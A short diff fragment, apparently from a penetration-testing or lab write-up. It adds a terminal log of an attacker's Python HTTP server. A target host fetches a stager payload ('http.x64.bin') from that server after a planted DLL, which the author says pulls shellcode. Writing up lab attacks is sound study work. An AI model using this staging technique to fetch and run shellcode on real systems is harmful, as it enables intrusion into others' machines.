@@ -248,5 +248,10 @@ smb: \>
 Ill plant the dll stager
 
 ```python
-
+❯❯❯ python3 -m http.server 80   
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+10.0.26.97 - - [31/Dec/2026 22:36:51] "GET /http.x64.bin HTTP/1.1" 200 -
 ```
+
+Then after a minute i get a request to my server that pulls the shellcode
+
